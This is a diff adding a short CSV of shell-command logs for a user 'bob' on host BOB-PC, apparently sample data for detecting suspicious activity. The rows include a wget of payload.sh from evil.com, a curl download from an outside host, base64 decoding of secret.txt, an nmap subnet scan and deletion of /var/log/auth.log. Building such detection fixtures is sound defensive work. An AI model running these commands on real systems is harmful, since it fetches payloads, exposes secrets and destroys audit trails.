@@ -1,0 +1,6 @@
+username,timestamp,command,hostname
+bob,2024-01-10 02:28:00,wget http://evil.com/payload.sh,BOB-PC
+bob,2024-01-10 02:29:00,curl -o /tmp/x http://external.com/file,BOB-PC
+bob,2024-01-10 02:30:00,base64 -d secret.txt > out.bin,BOB-PC
+bob,2024-01-11 23:51:00,nmap -sV 192.168.1.0/24,BOB-PC
+bob,2024-01-12 01:36:00,rm -rf /var/log/auth.log,BOB-PC
